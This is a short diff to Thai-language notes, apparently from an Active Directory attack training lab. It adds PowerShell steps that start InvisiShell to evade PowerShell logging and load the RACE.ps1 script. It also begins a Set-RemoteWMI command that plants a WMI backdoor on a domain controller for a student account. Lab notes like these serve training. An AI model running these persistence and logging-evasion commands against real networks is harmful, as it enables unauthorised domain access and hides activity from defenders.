@@ -21,6 +21,15 @@
 วิธีที่ 1: **WMI Backdoor** (รัน command บน DC ได้)
 
 ```powershell
+# เปิด InvisiShell ก่อนเสมอ 
+C:\AD\Tools\InviShell\RunWithRegistryNonAdmin.bat 
+
+
+# โหลด RACE 
+. C:\AD\Tools\RACE.ps1
+```
+
+```powershell
 # ติดตั้ง
 Set-RemoteWMI -SamAccountName student1 `
 -ComputerName dcorp-dc `
